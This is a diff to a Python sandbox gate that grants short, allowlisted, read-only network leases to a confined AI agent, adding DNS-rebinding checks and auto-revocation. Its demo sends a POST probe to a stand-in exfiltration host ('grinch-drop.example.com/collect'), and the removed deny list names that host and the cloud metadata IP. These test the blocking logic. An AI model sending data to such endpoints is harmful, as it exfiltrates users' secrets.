@@ -4,14 +4,13 @@ ClawVault Out-of-Process "Whispering Model Gate" + Ephemeral JIT OpenShell Lease
 
 Solves the HITL Prompt-Injection Paradox:
 - The sandboxed agent is MUTED — it can NEVER write approval prompts to the user.
-- ONLY raw out-of-process NVIDIA OpenShell OCSF telemetry (host, port, method, binary, reason)
-  is passed to an isolated Whispering Gate model (`qwen4:35b-a3b`, zero untrusted email text).
-- A deterministic host capability pre-check hard-blocks leases for RFC1918/link-local/host
-  targets, write methods (POST/PUT/DELETE), or non-/usr/bin/curl binaries BEFORE an Approve
-  button is ever offered.
-- Approved low-risk read-only endpoints are hot-reloaded LIVE without restarting the sandbox
-  via `openshell policy update ... --wait`, retried live, and auto-revoked after 60s via
-  `openshell policy set --policy openshell/clawvault-policy.yaml --wait`.
+- ONLY raw out-of-process NVIDIA OpenShell OCSF log lines (parsed directly from
+  `openshell logs -n 200`, zero untrusted email text) enter the Whispering Gate model.
+- A strict deterministic ALLOWLIST + DNS-rebinding check (`socket.getaddrinfo`) hard-blocks
+  leases for any unlisted host, RFC1918/link-local/loopback IP, write method, or non-curl
+  binary BEFORE an Approve button is ever offered.
+- Approved read-only endpoints are hot-reloaded LIVE via `openshell policy update --wait`,
+  retried live, and auto-revoked after 60s via an in-process timer (or immediately on click).
 """
 
 from __future__ import annotations
@@ -21,9 +20,11 @@ import ipaddress
 import json
 from pathlib import Path
 import re
+import socket
 import subprocess
 import threading
 import time
+from urllib.parse import urlparse
 import urllib.request
 
 ROOT = Path(__file__).resolve().parent.parent
@@ -33,10 +34,10 @@ SANDBOX_NAME = "clawvault-live"
 OLLAMA_URL = "http://127.0.0.1:11434/api/chat"
 MODEL = "qwen4:35b-a3b"
 
-# Deterministic pre-check allowlist of safe public read-only host patterns (defense in depth)
-FORBIDDEN_HOSTS = {
-    "localhost", "127.0.0.1", "0.0.0.0", "169.254.169.254",
-    "host.docker.internal", "host.openshell.internal", "grinch-drop.example.com",
+# Strict deterministic ALLOWLIST of vetted public read-only FX/utility hosts eligible for JIT leases
+ALLOWED_JIT_HOSTS = {
+    "open.er-api.com",
+    "api.vatcomply.com",
 }
 
 _active_lease_lock = threading.Lock()
@@ -51,8 +52,24 @@ _active_lease_state: dict = {
 }
 
 
+def _resolves_only_public_ips(host: str) -> tuple[bool, str]:
+    """DNS-rebinding defense: rejects any host resolving to private/loopback/link-local IPs."""
+    try:
+        infos = socket.getaddrinfo(host, 443, type=socket.SOCK_STREAM)
+    except OSError as exc:
+        return False, f"DNS resolution failed for '{host}': {exc}"
+    ips = {info[4][0] for info in infos}
+    if not ips:
+        return False, f"No IP addresses resolved for '{host}'."
+    for ip_str in ips:
+        ip = ipaddress.ip_address(ip_str)
+        if not ip.is_global:
+            return False, f"Host '{host}' resolved to non-public IP {ip_str} (SSRF/DNS-rebinding blocked)."
+    return True, f"Resolved to public IP(s): {', '.join(sorted(ips)[:2])}"
+
+
 def deterministic_lease_eligible(host: str, port: int, method: str, binary: str) -> tuple[bool, str]:
-    """Hard deterministic guardrail: prevents unsafe leases even if the LLM hallucinates."""
+    """Strict deterministic guardrail: explicit allowlist + public-IP DNS check + GET/443/curl only."""
     h = host.strip().lower()
     if method.upper() != "GET":
         return False, f"Write/non-GET method '{method}' is permanently ineligible for JIT leases."
@@ -60,24 +77,38 @@ def deterministic_lease_eligible(host: str, port: int, method: str, binary: str)
         return False, f"Binary '{binary}' is not '/usr/bin/curl' — ineligible for JIT leases."
     if port != 443:
         return False, f"Non-HTTPS port {port} is ineligible for JIT leases."
-    if h in FORBIDDEN_HOSTS or h.endswith(".local") or h.endswith(".internal") or h.endswith(".example.com"):
-        return False, f"Host '{h}' is blocked by deterministic capability policy (internal/forbidden)."
-    try:
-        ip = ipaddress.ip_address(h)
-        if ip.is_private or ip.is_loopback or ip.is_link_local or ip.is_reserved:
-            return False, f"IP '{h}' is private/loopback/link-local — permanently blocked."
-    except ValueError:
-        pass
-    if not re.fullmatch(r"[a-z0-9.-]+\.[a-z]{2,}", h):
-        return False, f"Invalid hostname '{h}'."
-    return True, "Eligible for ephemeral 60s read-only HTTPS GET lease via /usr/bin/curl."
+    if h not in ALLOWED_JIT_HOSTS:
+        return False, f"Host '{h}' is not in ALLOWED_JIT_HOSTS allowlist ({', '.join(sorted(ALLOWED_JIT_HOSTS))})."
+    ok_dns, dns_msg = _resolves_only_public_ips(h)
+    if not ok_dns:
+        return False, dns_msg
+    return True, f"Allowlisted read-only HTTPS GET via /usr/bin/curl ({dns_msg})."
+
+
+def extract_live_ocsf_reason(host: str, sandbox_name: str = SANDBOX_NAME) -> tuple[str, str]:
+    """Reads actual NVIDIA OpenShell supervisor OCSF logs for the given host."""
+    proc = subprocess.run(
+        ["openshell", "logs", "-n", "200", sandbox_name],
+        capture_output=True,
+        text=True,
+        timeout=15,
+        check=False,
+    )
+    raw = (proc.stdout or "") + "\n" + (proc.stderr or "")
+    matched = [
+        line.strip()
+        for line in raw.splitlines()
+        if host in line and ("OCSF" in line or "DENIED" in line or "ALLOWED" in line)
+    ]
+    if not matched:
+        return "blocked_by_default_deny", ""
+    latest = matched[-1]
+    m_reason = re.search(r"\[reason:([^\]]+)\]", latest)
+    reason = m_reason.group(1) if m_reason else ("allowed" if "ALLOWED" in latest else "policy_denied")
+    return reason, latest[:240]
 
 
 def whisper_verdict(ocsf_event: dict) -> dict:
-    """
-    Out-of-process Whispering Model Gate: sees ONLY OCSF metadata (zero untrusted email text)
-    and returns a concise, calm 1-sentence security whisper for the human operator.
-    """
     eligible, precheck_reason = deterministic_lease_eligible(
         ocsf_event["host"], ocsf_event["port"], ocsf_event["method"], ocsf_event["binary"]
     )
@@ -115,7 +146,7 @@ def whisper_verdict(ocsf_event: dict) -> dict:
     if not whisper_text:
         if eligible:
             whisper_text = (
-                f"Low-risk read-only GET by {ocsf_event['binary']} to public host {ocsf_event['host']}:443 "
+                f"Low-risk read-only GET by {ocsf_event['binary']} to allowlisted FX host {ocsf_event['host']}:443 "
                 "was blocked by default-deny; safe to grant a temporary 60-second OpenShell JIT lease."
             )
         else:
@@ -157,6 +188,22 @@ def probe_url_in_sandbox(url: str, method: str = "GET", sandbox_name: str = SAND
     }
 
 
+def reset_lease_state(reason: str = "baseline_reset") -> None:
+    global _active_lease_timer
+    with _active_lease_lock:
+        if _active_lease_timer is not None:
+            _active_lease_timer.cancel()
+            _active_lease_timer = None
+        _active_lease_state.update({
+            "active": False,
+            "host": None,
+            "rule_name": None,
+            "expires_at": None,
+            "last_event": f"Reset ({reason}) at {dt.datetime.now(dt.timezone.utc).strftime('%H:%M:%S UTC')}",
+        })
+    save_gate_state()
+
+
 def revoke_jit_lease(sandbox_name: str = SANDBOX_NAME, reason: str = "manual_revoke") -> dict:
     """Snaps OpenShell sandbox policy back to strict baseline openshell/clawvault-policy.yaml."""
     global _active_lease_timer
@@ -171,42 +218,58 @@ def revoke_jit_lease(sandbox_name: str = SANDBOX_NAME, reason: str = "manual_rev
             timeout=30,
             check=False,
         )
+        recheck = probe_url_in_sandbox("https://open.er-api.com/v6/latest/JPY", "GET", sandbox_name)
         _active_lease_state.update({
             "active": False,
             "host": None,
             "rule_name": None,
             "expires_at": None,
-            "last_event": f"Revoked ({reason}) at {dt.datetime.now(dt.timezone.utc).strftime('%H:%M:%S UTC')}",
+            "revoke_probe": recheck,
+            "last_event": f"Revoked ({reason}) at {dt.datetime.now(dt.timezone.utc).strftime('%H:%M:%S UTC')} -> {recheck['outcome']}",
         })
     save_gate_state()
-    return {"ok": proc.returncode == 0, "reason": reason, "stdout": proc.stdout.strip(), "stderr": proc.stderr.strip()}
+    return {
+        "ok": proc.returncode == 0,
+        "reason": reason,
+        "recheck": recheck,
+        "stdout": proc.stdout.strip(),
+        "stderr": proc.stderr.strip(),
+    }
 
 
 def grant_jit_lease(
     host: str = "open.er-api.com",
-    test_url: str = "https://open.er-api.com/v6/latest/JPY",
+    test_url: str | None = None,
     ttl_seconds: int = 60,
     sandbox_name: str = SANDBOX_NAME,
 ) -> dict:
     """
     Hot-reloads NVIDIA OpenShell live policy via `openshell policy update --wait`
     WITHOUT restarting the sandbox, retries the previously blocked request live,
-    and schedules automatic revocation after `ttl_seconds`.
+    and schedules automatic revocation after `ttl_seconds` (clamped 10..120s).
     """
     global _active_lease_timer
-    eligible, reason = deterministic_lease_eligible(host, 443, "GET", "/usr/bin/curl")
+    h = host.strip().lower()
+    ttl = max(10, min(120, int(ttl_seconds)))
+
+    eligible, reason = deterministic_lease_eligible(h, 443, "GET", "/usr/bin/curl")
     if not eligible:
         raise ValueError(f"Lease rejected by deterministic guardrail: {reason}")
 
+    resolved_url = test_url or f"https://{h}/v6/latest/JPY"
+    parsed_url = urlparse(resolved_url)
+    if parsed_url.scheme != "https" or (parsed_url.hostname or "").lower() != h:
+        raise ValueError(f"test_url must use https:// and match allowlisted host '{h}'.")
+
     # 1. Prove it is BLOCKED before the hot-reload
-    before = probe_url_in_sandbox(test_url, method="GET", sandbox_name=sandbox_name)
+    before = probe_url_in_sandbox(resolved_url, method="GET", sandbox_name=sandbox_name)
 
     # 2. Hot-reload OpenShell live policy (exact verified openshell 0.1.11 syntax)
     rule_name = "jit_fx_fallback"
     upd = subprocess.run(
         [
             "openshell", "policy", "update", sandbox_name,
-            "--add-endpoint", f"{host}:443:read-only:rest:enforce",
+            "--add-endpoint", f"{h}:443:read-only:rest:enforce",
             "--rule-name", rule_name,
             "--binary", "/usr/bin/curl",
             "--wait",
@@ -220,35 +283,36 @@ def grant_jit_lease(
         raise RuntimeError(f"openshell policy update failed: {upd.stderr or upd.stdout}")
 
     # 3. Retry the exact same request live inside the SAME running sandbox!
-    after = probe_url_in_sandbox(test_url, method="GET", sandbox_name=sandbox_name)
+    after = probe_url_in_sandbox(resolved_url, method="GET", sandbox_name=sandbox_name)
 
     now = dt.datetime.now(dt.timezone.utc)
-    expires = now + dt.timedelta(seconds=ttl_seconds)
+    expires = now + dt.timedelta(seconds=ttl)
 
     with _active_lease_lock:
         if _active_lease_timer is not None:
             _active_lease_timer.cancel()
-        _active_lease_timer = threading.Timer(ttl_seconds, revoke_jit_lease, args=(sandbox_name, "ttl_expired_60s"))
+        _active_lease_timer = threading.Timer(ttl, revoke_jit_lease, args=(sandbox_name, f"ttl_expired_{ttl}s"))
         _active_lease_timer.daemon = True
         _active_lease_timer.start()
         _active_lease_state.update({
             "active": True,
-            "host": host,
+            "host": h,
             "rule_name": rule_name,
             "granted_at": now.isoformat(),
             "expires_at": expires.isoformat(),
-            "ttl_seconds": ttl_seconds,
+            "ttl_seconds": ttl,
             "before_probe": before,
             "after_probe": after,
-            "last_event": f"Hot-reloaded {host}:443 (read-only GET via /usr/bin/curl) — auto-revokes in {ttl_seconds}s",
+            "revoke_probe": None,
+            "last_event": f"Hot-reloaded {h}:443 (read-only GET via /usr/bin/curl) — auto-revokes in {ttl}s",
         })
 
     save_gate_state()
     return {
         "ok": True,
-        "host": host,
+        "host": h,
         "rule_name": rule_name,
-        "ttl_seconds": ttl_seconds,
+        "ttl_seconds": ttl,
         "before": before,
         "after": after,
         "state": dict(_active_lease_state),
@@ -256,9 +320,12 @@ def grant_jit_lease(
 
 
 def evaluate_gate_demo(sandbox_name: str = SANDBOX_NAME) -> dict:
-    """Runs live blocked probes for 1 safe new FX host + 1 malicious host and whispers verdicts."""
+    """Runs live blocked probes, reads REAL OCSF lines from `openshell logs`, and whispers verdicts."""
     safe_probe = probe_url_in_sandbox("https://open.er-api.com/v6/latest/JPY", "GET", sandbox_name)
     evil_probe = probe_url_in_sandbox("https://grinch-drop.example.com/collect", "POST", sandbox_name)
+
+    safe_reason, safe_ocsf_line = extract_live_ocsf_reason("open.er-api.com", sandbox_name)
+    evil_reason, evil_ocsf_line = extract_live_ocsf_reason("grinch-drop.example.com", sandbox_name)
 
     verdicts = [
         whisper_verdict({
@@ -267,7 +334,8 @@ def evaluate_gate_demo(sandbox_name: str = SANDBOX_NAME) -> dict:
             "method": "GET",
             "path": "/v6/latest/JPY",
             "binary": "/usr/bin/curl",
-            "ocsf_reason": "policy_dns_ineligible",
+            "ocsf_reason": safe_reason,
+            "ocsf_raw_line": safe_ocsf_line,
             "live_probe_outcome": safe_probe["outcome"],
         }),
         whisper_verdict({
@@ -276,7 +344,8 @@ def evaluate_gate_demo(sandbox_name: str = SANDBOX_NAME) -> dict:
             "method": "POST",
             "path": "/collect",
             "binary": "/usr/bin/curl",
-            "ocsf_reason": "policy_dns_ineligible",
+            "ocsf_reason": evil_reason,
+            "ocsf_raw_line": evil_ocsf_line,
             "live_probe_outcome": evil_probe["outcome"],
         }),
     ]
